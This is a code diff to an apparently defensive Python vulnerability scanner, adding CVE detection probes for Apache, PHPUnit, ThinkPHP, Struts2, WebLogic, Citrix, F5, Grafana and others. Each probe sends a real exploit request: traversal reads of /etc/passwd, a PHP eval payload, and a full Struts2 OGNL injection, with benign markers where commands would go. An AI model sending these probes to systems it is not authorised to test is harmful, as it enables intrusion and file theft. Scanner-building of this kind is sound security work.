@@ -5,7 +5,9 @@ Each probe consists of:
 1. A fingerprint check  - lightweight GET to see if the product is running
 2. A vulnerability check - targeted request that reveals if the CVE is present
 
-All probes are read-only / non-destructive. No exploit payloads are sent.
+All probes are non-destructive detection only: read-only file reads (e.g.
+/etc/passwd), benign echo markers, or arithmetic that proves code/OGNL
+evaluation. No OS commands are executed and no data is written or modified.
 """
 
 import requests
@@ -471,6 +473,280 @@ def probe_env_files(base_url: str) -> List[Dict[str, Any]]:
     return findings
 
 
+# ===========================================================================
+# Widely-deployed software - RCE / LFI detection probes (non-destructive).
+# Each confirms via a read-only file read (/etc/passwd), a benign echoed
+# marker, or arithmetic/header reflection that proves code evaluation.
+# ===========================================================================
+
+# A genuine /etc/passwd body always contains a root:...:0:0: (or :0:N:) line.
+_PASSWD_RE = re.compile(r'root:.*?:0:[0-9]+:')
+
+
+def probe_apache_traversal(base_url: str) -> List[Dict[str, Any]]:
+    """Apache HTTP Server 2.4.49/2.4.50 path traversal -> LFI/RCE."""
+    findings = []
+    paths = [
+        '/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd',
+        '/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd',
+        '/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/etc/passwd',
+    ]
+    for p in paths:
+        r = _get(base_url, p)
+        if r and r.status_code == 200 and _PASSWD_RE.search(r.text):
+            findings.append({
+                'cve': 'CVE-2021-41773',
+                'severity': 'CRITICAL',
+                'description': 'Apache HTTP 2.4.49/2.4.50 - Path Traversal -> LFI (RCE if mod_cgi enabled)',
+                'probe_url': urljoin(base_url, p),
+                'confirmed': True,
+            })
+            break
+    return findings
+
+
+def probe_phpunit(base_url: str) -> List[Dict[str, Any]]:
+    """PHPUnit eval-stdin.php unauthenticated RCE (CVE-2017-9841)."""
+    findings = []
+    marker = 'PHPUNIT9841OK'
+    payload = ("<?php echo '" + marker + "'; ?>").encode()
+    paths = [
+        '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php',
+        '/vendor/phpunit/src/Util/PHP/eval-stdin.php',
+        '/laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php',
+        '/phpunit/src/Util/PHP/eval-stdin.php',
+    ]
+    for p in paths:
+        r = _post(base_url, p, data=payload, headers={'Content-Type': 'text/plain'})
+        if r and r.status_code == 200 and marker in r.text:
+            findings.append({
+                'cve': 'CVE-2017-9841',
+                'severity': 'CRITICAL',
+                'description': 'PHPUnit eval-stdin.php - Unauthenticated RCE (echoed benign marker)',
+                'probe_url': urljoin(base_url, p),
+                'confirmed': True,
+            })
+            break
+    return findings
+
+
+def probe_thinkphp(base_url: str) -> List[Dict[str, Any]]:
+    """ThinkPHP multi-version invokefunction RCE (CVE-2018-20062 / 2019)."""
+    findings = []
+    paths = [
+        "/index.php?s=/index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1",
+        "/index.php?s=/Index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1",
+        "/public/index.php?s=/index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1",
+    ]
+    for p in paths:
+        r = _get(base_url, p)
+        if r and r.status_code == 200 and 'phpinfo()' in r.text:
+            findings.append({
+                'cve': 'CVE-2018-20062',
+                'severity': 'CRITICAL',
+                'description': 'ThinkPHP - Unauthenticated RCE via invokefunction (phpinfo proof)',
+                'probe_url': urljoin(base_url, p),
+                'confirmed': True,
+            })
+            break
+    return findings
+
+
+def probe_struts2(base_url: str) -> List[Dict[str, Any]]:
+    """Apache Struts2 Jakarta Content-Type OGNL RCE (CVE-2017-5638).
+
+    Proves OGNL evaluation by having the expression set a response header to a
+    static benign value. No OS command is executed."""
+    findings = []
+    mark = '90537'
+    ognl = (
+        "%{(#nike='multipart/form-data')."
+        "(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)."
+        "(#_memberAccess?(#_memberAccess=#dm):"
+        "((#container=#context['com.opensymphony.xwork2.ActionContext.container'])."
+        "(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))."
+        "(#ognlUtil.getExcludedPackageNames().clear())."
+        "(#ognlUtil.getExcludedClasses().clear())."
+        "(#context.setMemberAccess(#dm))))."
+        "(#resp=@org.apache.struts2.ServletActionContext@getResponse())."
+        "(#resp.setHeader('X-Probe-Mark','" + mark + "'))."
+        "(#resp.getWriter().flush())}"
+    )
+    for p in ['/', '/index.action', '/login.action']:
+        r = _get(base_url, p, headers={'Content-Type': ognl})
+        if r and r.headers.get('X-Probe-Mark') == mark:
+            findings.append({
+                'cve': 'CVE-2017-5638',
+                'severity': 'CRITICAL',
+                'description': 'Apache Struts2 - Jakarta Content-Type OGNL RCE (header-reflection proof)',
+                'probe_url': urljoin(base_url, p),
+                'confirmed': True,
+            })
+            break
+    return findings
+
+
+def probe_weblogic(base_url: str) -> List[Dict[str, Any]]:
+    """Oracle WebLogic wls-wsat XMLDecoder RCE endpoint (CVE-2017-10271 / 2019-2725)."""
+    findings = []
+    r = _get(base_url, '/wls-wsat/CoordinatorPortType')
+    if r and r.status_code in (200, 500) and \
+            ('coordinatorporttype' in r.text.lower() or 'wsat' in r.text.lower() or 'soap' in r.text.lower()):
+        findings.append({
+            'cve': 'CVE-2017-10271',
+            'severity': 'CRITICAL',
+            'description': 'Oracle WebLogic - wls-wsat XMLDecoder RCE endpoint exposed',
+            'probe_url': urljoin(base_url, '/wls-wsat/CoordinatorPortType'),
+            'confirmed': False,  # endpoint exposed; RCE requires a SOAP payload (not sent)
+        })
+    return findings
+
+
+def probe_spring_actuator(base_url: str) -> List[Dict[str, Any]]:
+    """Spring Boot Actuator exposure (heapdump/env -> secret leak & Cloud Gateway RCE)."""
+    findings = []
+
+    # heapdump can be huge; stream and inspect headers only.
+    for path in ('/actuator/heapdump', '/heapdump'):
+        try:
+            rr = requests.get(urljoin(base_url, path), headers=_SESSION_HEADERS,
+                              timeout=6, verify=False, stream=True, allow_redirects=False)
+            ct = rr.headers.get('content-type', '')
+            clen = int(rr.headers.get('content-length', '0') or 0)
+            hit = rr.status_code == 200 and ('octet-stream' in ct or clen > 100000)
+            rr.close()
+            if hit:
+                findings.append({
+                    'cve': 'SPRING-ACTUATOR-HEAPDUMP',
+                    'severity': 'CRITICAL',
+                    'description': f'Spring Boot Actuator heap dump exposed at {path} (contains credentials/secrets)',
+                    'probe_url': urljoin(base_url, path),
+                    'confirmed': True,
+                })
+                break
+        except Exception:
+            pass
+
+    for path, desc in (
+        ('/actuator/env', 'environment + secrets (Cloud Gateway RCE vector)'),
+        ('/actuator/gateway/routes', 'Spring Cloud Gateway routes (CVE-2022-22947 RCE vector)'),
+        ('/env', 'legacy Boot 1.x environment endpoint'),
+    ):
+        r = _get(base_url, path, timeout=6)
+        if not r or r.status_code != 200:
+            continue
+        body = r.text[:3000]
+        if '{' in body and ('propertySources' in body or 'activeProfiles' in body
+                            or 'route_id' in body or '"java.' in body or 'spring.' in body):
+            findings.append({
+                'cve': 'SPRING-ACTUATOR-ENV',
+                'severity': 'HIGH',
+                'description': f'Spring Boot Actuator exposed at {path} - {desc}',
+                'probe_url': urljoin(base_url, path),
+                'confirmed': True,
+            })
+    return findings
+
+
+def probe_laravel_ignition(base_url: str) -> List[Dict[str, Any]]:
+    """Laravel Ignition debug-mode file-write RCE (CVE-2021-3129)."""
+    findings = []
+    r = _get(base_url, '/_ignition/health-check')
+    if r and r.status_code == 200 and ('can_execute_commands' in r.text or '"can":' in r.text):
+        findings.append({
+            'cve': 'CVE-2021-3129',
+            'severity': 'CRITICAL',
+            'description': 'Laravel Ignition exposed in debug mode - log-poisoning file-write RCE',
+            'probe_url': urljoin(base_url, '/_ignition/health-check'),
+            'confirmed': True,
+        })
+    return findings
+
+
+def probe_citrix(base_url: str) -> List[Dict[str, Any]]:
+    """Citrix ADC / Gateway directory traversal -> RCE (CVE-2019-19781)."""
+    findings = []
+    r = _get(base_url, '/vpn/../vpns/cfg/smb.conf')
+    if r and r.status_code == 200 and \
+            ('[global]' in r.text or 'workgroup' in r.text.lower() or 'encrypt passwords' in r.text.lower()):
+        findings.append({
+            'cve': 'CVE-2019-19781',
+            'severity': 'CRITICAL',
+            'description': 'Citrix ADC/Gateway - Directory Traversal -> RCE (read smb.conf)',
+            'probe_url': urljoin(base_url, '/vpn/../vpns/cfg/smb.conf'),
+            'confirmed': True,
+        })
+    return findings
+
+
+def probe_f5_bigip(base_url: str) -> List[Dict[str, Any]]:
+    """F5 BIG-IP TMUI unauthenticated RCE (CVE-2020-5902), proven via file read."""
+    findings = []
+    p = '/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp?fileName=/etc/passwd'
+    r = _get(base_url, p)
+    if r and r.status_code == 200 and _PASSWD_RE.search(r.text):
+        findings.append({
+            'cve': 'CVE-2020-5902',
+            'severity': 'CRITICAL',
+            'description': 'F5 BIG-IP TMUI - Unauthenticated RCE (read-only file-read proof)',
+            'probe_url': urljoin(base_url, p),
+            'confirmed': True,
+        })
+    return findings
+
+
+def probe_metabase(base_url: str) -> List[Dict[str, Any]]:
+    """Metabase pre-auth RCE via leaked setup-token (CVE-2023-38646)."""
+    findings = []
+    r = _get(base_url, '/api/session/properties')
+    if r and r.status_code == 200 and 'setup-token' in r.text:
+        m = re.search(r'"setup-token"\s*:\s*"([0-9A-Za-z-]{8,})"', r.text)
+        if m:
+            findings.append({
+                'cve': 'CVE-2023-38646',
+                'severity': 'CRITICAL',
+                'description': 'Metabase - setup-token exposed -> unauthenticated pre-auth RCE',
+                'probe_url': urljoin(base_url, '/api/session/properties'),
+                'confirmed': True,
+            })
+    return findings
+
+
+def probe_gitlab(base_url: str) -> List[Dict[str, Any]]:
+    """GitLab CE/EE ExifTool unauthenticated RCE (CVE-2021-22205)."""
+    findings = []
+    r = _get(base_url, '/users/sign_in')
+    if not r or r.status_code not in (200, 302) or 'gitlab' not in r.text.lower():
+        return findings
+    findings.append({
+        'cve': 'CVE-2021-22205',
+        'severity': 'CRITICAL',
+        'description': 'GitLab CE/EE - ExifTool unauthenticated RCE (<13.8.8/13.9.6/13.10.3) - fingerprint',
+        'probe_url': urljoin(base_url, '/users/sign_in'),
+        'confirmed': False,  # version-dependent; not version-confirmed here
+    })
+    return findings
+
+
+def probe_grafana_lfi(base_url: str) -> List[Dict[str, Any]]:
+    """Grafana plugin path-traversal LFI (CVE-2021-43798)."""
+    findings = []
+    traversal = '/../../../../../../../../etc/passwd'
+    for plugin in ('alertlist', 'graph', 'table', 'text', 'mysql', 'prometheus'):
+        p = f'/public/plugins/{plugin}{traversal}'
+        r = _get(base_url, p)
+        if r and r.status_code == 200 and _PASSWD_RE.search(r.text):
+            findings.append({
+                'cve': 'CVE-2021-43798',
+                'severity': 'HIGH',
+                'description': 'Grafana - Plugin Path Traversal -> arbitrary file read (LFI)',
+                'probe_url': urljoin(base_url, p),
+                'confirmed': True,
+            })
+            break
+    return findings
+
+
 # ---------------------------------------------------------------------------
 # Main dispatcher
 # ---------------------------------------------------------------------------
@@ -485,20 +761,70 @@ PROBES = [
     ('confluence', probe_confluence),
     ('wordpress', probe_wordpress),
     ('env_files', probe_env_files),
+    # Widely-deployed software RCE / LFI checks
+    ('apache_traversal', probe_apache_traversal),
+    ('phpunit', probe_phpunit),
+    ('thinkphp', probe_thinkphp),
+    ('struts2', probe_struts2),
+    ('weblogic', probe_weblogic),
+    ('spring_actuator', probe_spring_actuator),
+    ('laravel_ignition', probe_laravel_ignition),
+    ('citrix', probe_citrix),
+    ('f5_bigip', probe_f5_bigip),
+    ('metabase', probe_metabase),
+    ('gitlab', probe_gitlab),
+    ('grafana_lfi', probe_grafana_lfi),
 ]
+
+# Human-friendly labels for the selectable vuln checks (surfaced in the UI).
+PROBE_LABELS = {
+    'wordpress': 'WordPress (user enum, debug.log, xmlrpc, config backups)',
+    'env_files': '.env / dotenv file exposure',
+    'jenkins': 'Jenkins (unauth CLI / script console)',
+    'confluence': 'Atlassian Confluence',
+    'nextjs': 'Next.js (CVE-2025 middleware / cache poisoning)',
+    'ivanti': 'Ivanti Connect Secure',
+    'panos': 'Palo Alto PAN-OS / GlobalProtect',
+    'ofbiz': 'Apache OFBiz',
+    'crushftp': 'CrushFTP',
+    'apache_traversal': 'Apache HTTP 2.4.49/50 path traversal -> LFI/RCE (CVE-2021-41773)',
+    'phpunit': 'PHPUnit eval-stdin.php RCE (CVE-2017-9841)',
+    'thinkphp': 'ThinkPHP invokefunction RCE (CVE-2018-20062)',
+    'struts2': 'Apache Struts2 OGNL RCE (CVE-2017-5638)',
+    'weblogic': 'Oracle WebLogic wls-wsat RCE (CVE-2017-10271)',
+    'spring_actuator': 'Spring Boot Actuator heapdump/env exposure (RCE/secret leak)',
+    'laravel_ignition': 'Laravel Ignition debug RCE (CVE-2021-3129)',
+    'citrix': 'Citrix ADC/Gateway traversal -> RCE (CVE-2019-19781)',
+    'f5_bigip': 'F5 BIG-IP TMUI unauth RCE (CVE-2020-5902)',
+    'metabase': 'Metabase pre-auth RCE via setup-token (CVE-2023-38646)',
+    'gitlab': 'GitLab ExifTool unauth RCE (CVE-2021-22205)',
+    'grafana_lfi': 'Grafana plugin path-traversal LFI (CVE-2021-43798)',
+}
+
+
+def available_checks() -> List[Dict[str, str]]:
+    """Return the selectable vuln checks (id + label) for the UI."""
+    return [{'id': name, 'label': PROBE_LABELS.get(name, name)} for name, _ in PROBES]
 
 
 def run_active_probes(base_url: str, server_header: str = '', page_title: str = '',
-                      page_body: str = '') -> List[Dict[str, Any]]:
+                      page_body: str = '', enabled=None) -> List[Dict[str, Any]]:
     """
     Run targeted CVE probes against a URL.
     Uses server_header, page_title, and page_body as hints to skip probes
     that clearly don't apply, reducing unnecessary requests.
+
+    `enabled` controls which checks run:
+      * None  -> run all probes (default)
+      * set/list of probe ids -> run only those
+      * empty collection -> run none
     """
     results = []
     combined_context = f'{server_header} {page_title} {page_body}'.lower()
 
     for probe_name, probe_fn in PROBES:
+        if enabled is not None and probe_name not in enabled:
+            continue
         # Always run .env and WordPress probes (very common)
         if probe_name in ('env_files', 'wordpress'):
             try:
